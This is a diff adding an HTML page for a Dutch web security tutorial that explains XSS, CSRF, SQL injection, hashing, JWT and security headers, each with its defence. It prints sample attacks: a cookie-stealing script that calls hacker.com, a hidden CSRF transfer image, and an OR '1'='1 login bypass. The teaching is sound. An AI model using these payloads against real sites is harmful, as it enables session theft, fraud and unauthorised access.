@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Web Security Tutorial - JS Learn</title>
+  <link rel="stylesheet" href="styles.css">
+  <link href="https://fonts.googleapis.com/css2?family=Outfit:wght@300;400;500;600;700;800&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=Fira+Code:wght@400;500;600&display=swap" rel="stylesheet">
+</head>
+<body class="dark-theme">
+  
+  <nav class="navbar">
+    <div class="container nav-container">
+      <a href="index.html" class="logo"><span data-i18n="nav.home">JS Learn</span></a>
+      <button class="mobile-menu-toggle">☰</button>
+      <ul class="nav-menu">
+        <li><a href="index.html"><span data-i18n="nav.home">Home</span></a></li>
+        <li><a href="html-tutorial.html"><span data-i18n="nav.html">HTML</span></a></li>
+        <li><a href="css-tutorial.html"><span data-i18n="nav.css">CSS</span></a></li>
+        <li><a href="js-tutorials.html"><span data-i18n="nav.js">JS</span></a></li>
+        <li><a href="react-tutorials.html"><span data-i18n="nav.react">React</span></a></li>
+        <li><a href="nodejs-tutorials.html"><span data-i18n="nav.node">Node</span></a></li>
+        <li class="dropdown">
+          <a href="#" class="active"><span data-i18n="nav.more">Meer</span> ▾</a>
+          <ul class="dropdown-menu">
+            <li><a href="apis-json.html">JSON/APIs</a></li>
+            <li><a href="git-tutorial.html">Git & GitHub</a></li>
+            <li><a href="typescript-tutorial.html">TypeScript</a></li>
+            <li><a href="nextjs-tutorial.html">Next.js</a></li>
+            <li><a href="databases.html">Databases</a></li>
+            <li><a href="web-security.html">Web Security</a></li>
+            <li><a href="deployment.html">Deployment</a></li>
+            <li><a href="performance.html">Performance</a></li>
+            <li><a href="testing.html">Testing</a></li>
+            <li><a href="realtime-apps.html">Real-time</a></li>
+            <li><a href="ai-web-dev.html">AI Web Dev</a></li>
+            <li><a href="advanced-concepts.html">Advanced JS</a></li>
+          </ul>
+        </li>
+        <li><a href="projects.html"><span data-i18n="nav.projects">Projects</span></a></li>
+        <li><a href="challenges.html"><span data-i18n="nav.challenges">Challenges</span></a></li>
+        <li><a href="interview.html"><span data-i18n="nav.interview">Interview</span></a></li>
+      </ul>
+      <button class="theme-toggle" aria-label="Toggle theme">🌗</button>
+    </div>
+  </nav>
+
+
+  <div class="main-layout">
+    <aside class="sidebar">
+      <h3>Web Security</h3>
+      <div class="sidebar-section">
+        <h4>Security Basis</h4>
+        <ul>
+          <li><a href="#sec-intro">Waarom Web Security?</a></li>
+          <li><a href="#security-headers">Security Headers</a></li>
+        </ul>
+      </div>
+      <div class="sidebar-section">
+        <h4>Veelvoorkomende Aanvallen</h4>
+        <ul>
+          <li><a href="#xss-attacks">XSS (Cross-Site Scripting)</a></li>
+          <li><a href="#csrf-attacks">CSRF (Cross-Site Request Forgery)</a></li>
+          <li><a href="#sql-injection">SQL Injection</a></li>
+        </ul>
+      </div>
+      <div class="sidebar-section">
+        <h4>Inlogsystemen</h4>
+        <ul>
+          <li><a href="#jwt-tokens">JWT (JSON Web Tokens)</a></li>
+          <li><a href="#password-hashing">Password Hashing</a></li>
+        </ul>
+      </div>
+    </aside>
+
+    <main class="main-content">
+      <div class="container">
+        <h1>Web Security Masterclass</h1>
+        <p>Leer hoe je onkraakbare websites bouwt. Van het voorkomen van hacks tot het veilig opslaan van gebruikersdata.</p>
+
+        <div id="sec-intro" class="lesson">
+          <h2>De Digitale Deursloten</h2>
+          <p>Security is niet iets wat je achteraf toevoegt; het moet in elke regel code zitten die je schrijft. Een onveilige website kan leiden tot gestolen wachtwoorden, data-lekken en reputatieschade. Het gaat om het beschermen van je gebruikers en hun vertrouwen.</p>
+          
+          <div class="analogy">
+            <h4>De Nachtclub Analogie</h4>
+            <p>Een website zonder security is als een nachtclub zonder beveiliger bij de deur. Iedereen kan naar binnen, de kassa plunderen en het feestje verpesten. Web Security is de uitsmijter die controleert wie er binnenkomt, hun ID valideert, en zorgt dat ze niets gevaarlijks mee naar binnen nemen.</p>
+          </div>
+
+          <h3>De 3 pijlers van Security (CIA Triad):</h3>
+          <ul>
+            <li><strong>Confidentialiteit:</strong> Alleen de juiste mensen kunnen de data zien.</li>
+            <li><strong>Integriteit:</strong> De data kan niet stiekem worden veranderd tijdens opslag of verzending.</li>
+            <li><strong>Beschikbaarheid:</strong> De website blijft online en functioneel, zelfs tijdens een aanval.</li>
+          </ul>
+        </div>
+
+        <div id="xss-attacks" class="lesson">
+          <h2>Je eigen code tegen je gebruikt (XSS)</h2>
+          <p>XSS (Cross-Site Scripting) gebeurt wanneer een aanvaller kwaadaardige JavaScript in jouw website injecteert. Dit script draait in de browser van je gebruikers, waardoor hackers sessie-cookies kunnen stelen, gebruikers kunnen omleiden of je site kunnen aanpassen.</p>
+          
+          <div class="code-block">
+&lt;!-- Een aanvaller typt dit in je zoekveld: --&gt;
+&lt;script&gt;fetch('http://hacker.com?cookie=' + document.cookie)&lt;/script&gt;
+          </div>
+
+          <div class="important">
+            <h4>Professionele verdediging tegen XSS:</h4>
+            <ul>
+              <li><strong>Output Escaping:</strong> Zet HTML karakters om (bijv. &lt; wordt &amp;lt;) zodat de browser ze niet als code uitvoert.</li>
+              <li><strong>Input Sanitization:</strong> Gebruik bibliotheken zoals DOMPurify om gevaarlijke HTML-tags uit gebruikersinvoer te verwijderen voordat je het toont.</li>
+              <li><strong>Content Security Policy (CSP):</strong> Een krachtige header die de browser vertelt welke scriptbronnen vertrouwd zijn, waardoor onbekende kwaadaardige scripts worden geblokkeerd.</li>
+            </ul>
+          </div>
+        </div>
+
+        <div id="csrf-attacks" class="lesson">
+          <h2>CSRF: De Onzichtbare Actie</h2>
+          <p>CSRF (Cross-Site Request Forgery) dwingt een ingelogde gebruiker om onbedoelde acties uit te voeren op een webapplicatie waar hij momenteel is geauthenticeerd. Het maakt misbruik van het vertrouwen dat een site heeft in de browser van de gebruiker.</p>
+          
+          <div class="analogy">
+            <h4>De Handtekening Analogie</h4>
+            <p>Het is alsof iemand een officieel bankoverschrijvingsdocument onder je neus schuift terwijl je bezig bent, en jij zet per ongeluk je handtekening omdat je al 'ingelogd' was aan je bureau. De bank ziet jouw geldige handtekening en voert de transactie van jouw geld naar de hacker uit.</p>
+          </div>
+
+          <div class="code-block">
+&lt;!-- Een hacker zet dit op zijn eigen site: --&gt;
+&lt;img src="https://jouwbank.nl/overmaken?bedrag=1000&amp;naar=hacker" style="display:none"&gt;
+          </div>
+
+          <div class="important">
+            <h4>De Gouden Standaard: Anti-CSRF Tokens</h4>
+            <p>Stuur bij elk formulier of actie die data verandert (POST, PUT, DELETE) een uniek, onvoorspelbaar geheim token mee. De server controleert dit token, wat garandeert dat de actie echt door de gebruiker is gestart en niet door een andere site.</p>
+          </div>
+        </div>
+
+        <div id="sql-injection" class="lesson">
+          <h2>SQL Injection: Database Hijacking</h2>
+          <p>SQLi vindt plaats wanneer een aanvaller kwaadaardige SQL-code toevoegt aan een invoerveld, die vervolgens door jouw database wordt uitgevoerd. Dit kan leiden tot ongeautoriseerde toegang tot data, verwijdering van gegevens, of zelfs volledige controle over de server.</p>
+          
+          <div class="code-block">
+// Slechte code (kwetsbaar):
+let query = "SELECT * FROM users WHERE username = '" + userInput + "'";
+
+// Hacker typt: admin' OR '1'='1
+// Resultaat: SELECT * FROM users WHERE username = 'admin' OR '1'='1'
+// De hacker is nu ingelogd als admin!
+          </div>
+
+          <div class="important">
+            <h4>De Enige Echte Oplossing: Prepared Statements</h4>
+            <p>Gebruik nooit string-concatenatie of template literals om queries te bouwen met gebruikersinvoer. Gebruik parameterized queries (placeholders zoals ? of :id). Dit zorgt ervoor dat de database de invoer strikt als data behandelt en nooit als uitvoerbare code.</p>
+          </div>
+        </div>
+
+        <div id="password-hashing" class="lesson">
+          <h2>Wachtwoorden: Hashing is Verplicht</h2>
+          <p>Wachtwoorden mogen NOOIT als gewone tekst worden opgeslagen. Als je database wordt gehackt, betekenen wachtwoorden in platte tekst dat elk gebruikersaccount direct overal op het web gevaar loopt.</p>
+          
+          <div class="tip">
+            <h4>Gebruik Industrie Standaarden (Bcrypt/Argon2)</h4>
+            <p>Hashing gebruikt een eenrichtings-algoritme om een wachtwoord om te zetten in een unieke reeks tekens die niet kan worden teruggedraaid. Door een 'salt' toe te voegen, maken we het hackers nog moeilijker om voorgeprogrammeerde tabellen (rainbow tables) te gebruiken om ze te kraken.</p>
+          </div>
+        </div>
+
+        <div id="jwt-tokens" class="lesson">
+          <h2>JWT: Moderne Authenticatie</h2>
+          <p>JSON Web Tokens maken staatloze authenticatie mogelijk. In plaats van dat de server elke sessie moet onthouden, draagt de gebruiker een cryptografisch ondertekend token dat bewijst wie ze zijn.</p>
+          
+          <p>Zie een JWT als een digitaal, hoogbeveiligd festival-polsbandje. Je laat één keer je ID zien (inloggen), krijgt het bandje (token), en zolang je het draagt, laten de beveiligers (server) je binnen in VIP-ruimtes zonder opnieuw naar je ID te vragen.</p>
+
+          <div class="tip">
+            <p><strong>Security Pro Tip:</strong> Sla JWT's altijd op in <code>HttpOnly</code> en <code>Secure</code> cookies. Dit voorkomt dat ze gestolen worden door XSS-scripts en zorgt dat ze alleen over beveiligde verbindingen worden verzonden.</p>
+          </div>
+        </div>
+
+        <div id="security-headers" class="lesson">
+          <h2>Security Headers: De extra muur</h2>
+          <p>HTTP-headers kunnen de browser vertellen hoe hij zich moet gedragen om de veiligheid te verhogen.</p>
+          
+          <div class="important">
+            <h4>Belangrijke headers:</h4>
+            <ul>
+              <li><strong>HSTS:</strong> Dwingt de browser om alleen HTTPS te gebruiken.</li>
+              <li><strong>X-Frame-Options:</strong> Voorkomt Clickjacking door te verbieden dat je site in een iframe van een andere site wordt geladen.</li>
+              <li><strong>X-Content-Type-Options:</strong> Voorkomt dat de browser gaat "raden" naar het bestandstype (MIME-sniffing).</li>
+            </ul>
+          </div>
+        </div>
+
+      </div>
+    </main>
+  </div>
+
+  <footer class="footer">
+    <div class="container footer-container">
+      <div class="footer-grid">
+        <div class="footer-brand">
+          <h4>JS Learn</h4>
+          <p>The premium platform for modern web development.</p>
+        </div>
+      </div>
+    </div>
+  </footer>
+
+  <script src="script.js"></script>
+
+  
+  
+  <!-- i18next Translation -->
+  
+  
+  
+
+  <!-- i18next Translation -->
+  <script src="https://unpkg.com/i18next@21.6.10/dist/umd/i18next.min.js"></script>
+  <script src="js/i18n-init.js"></script>
+  <button id="lang-toggle" class="theme-toggle" style="margin-right: 10px;" onclick="toggleLanguage()">NL</button>
+</body>
+</html>
